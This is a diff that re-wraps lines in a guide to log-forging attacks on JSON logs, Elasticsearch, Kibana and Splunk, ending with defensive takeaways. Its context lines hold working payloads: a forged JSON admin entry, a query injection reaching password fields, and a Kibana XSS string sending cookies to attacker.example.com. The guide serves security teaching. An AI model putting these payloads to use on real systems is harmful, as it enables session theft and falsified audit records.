@@ -2,7 +2,10 @@
 
 ## Overview
 
-Modern apps use structured logging (JSON, XML) and centralized aggregation (Elasticsearch, Splunk, Kibana, Loki). Advanced log forging exploits these formats: adds false fields, corrupts parsing, triggers stored XSS in log viewers, manipulates SIEM queries, exploits Elasticsearch indexing.
+Modern apps use structured logging (JSON, XML) and centralized aggregation
+(Elasticsearch, Splunk, Kibana, Loki). Advanced log forging exploits these
+formats: adds false fields, corrupts parsing, triggers stored XSS in log
+viewers, manipulates SIEM queries, exploits Elasticsearch indexing.
 
 ## Structured JSON Log Injection
 
@@ -34,7 +37,8 @@ First-key-wins or last-key-wins determines which `action` takes precedence.
 user1"}{"timestamp":"2026-03-15T10:30:01Z","level":"INFO","user":"admin","action":"export_database","status":"success
 ```
 
-Closes current JSON object, starts new forged one — log processor ingests two entries.
+Closes current JSON object, starts new forged one — log processor ingests two
+entries.
 
 ## Elasticsearch Injection
 
@@ -48,7 +52,8 @@ Analysts searching for admin activity find forged entry.
 
 ### Index Mapping Conflict
 
-Inject value with different type — causes mapping conflict corrupting entire index:
+Inject value with different type — causes mapping conflict corrupting entire
+index:
 
 ```
 {"user_id": "not_a_number_anymore"}
@@ -62,28 +67,33 @@ Elasticsearch rejects subsequent legitimate log entries → logging blind spot.
 user1 OR level:CRITICAL OR _exists_:password
 ```
 
-Analyst searching for this user expands query to include all CRITICAL entries and password fields.
+Analyst searching for this user expands query to include all CRITICAL entries
+and password fields.
 
 ## Kibana Stored XSS
 
-Kibana renders log field values in browser. XSS in log entries executes in analyst's session:
+Kibana renders log field values in browser. XSS in log entries executes in
+analyst's session:
 
 ```
 <img src=x onerror="fetch('https://attacker.example.com/steal?cookie='+document.cookie)">
 ```
 
-High-value targets: Kibana with Elasticsearch superuser privileges, SOC dashboards, compliance audit interfaces.
+High-value targets: Kibana with Elasticsearch superuser privileges, SOC
+dashboards, compliance audit interfaces.
 
 ## Splunk Field Extraction Manipulation
 
-Splunk auto-extracts fields via regex. Inject content matching extraction patterns:
+Splunk auto-extracts fields via regex. Inject content matching extraction
+patterns:
 
 ```
 # If src_ip extracted via \d+\.\d+\.\d+\.\d+
 normal_action from src_ip=10.0.0.1 status=success user=admin
 ```
 
-Splunk creates `src_ip=10.0.0.1`, `status=success`, `user=admin` as searchable fields — all attacker-controlled.
+Splunk creates `src_ip=10.0.0.1`, `status=success`, `user=admin` as searchable
+fields — all attacker-controlled.
 
 ## ANSI Escape Sequence Injection
 
@@ -132,8 +142,11 @@ Rare but critical — write attacker-controlled content to arbitrary paths.
 
 ## Key Takeaways
 
-- Structured logging (JSON/XML) not immune — JSON control chars add fields or break structure
-- Elasticsearch indexing creates secondary attack surface: type conflicts, query injection, mapping corruption
+- Structured logging (JSON/XML) not immune — JSON control chars add fields or
+  break structure
+- Elasticsearch indexing creates secondary attack surface: type conflicts, query
+  injection, mapping corruption
 - Kibana XSS targets security analysts — high-privilege victims
 - ANSI escapes hide entries, manipulate terminal, rarely execute commands
-- Defense: parameterized logging APIs (not string concat); sanitize output in viewers; strict Elasticsearch mappings; strip ANSI from stored logs
+- Defense: parameterized logging APIs (not string concat); sanitize output in
+  viewers; strict Elasticsearch mappings; strip ANSI from stored logs
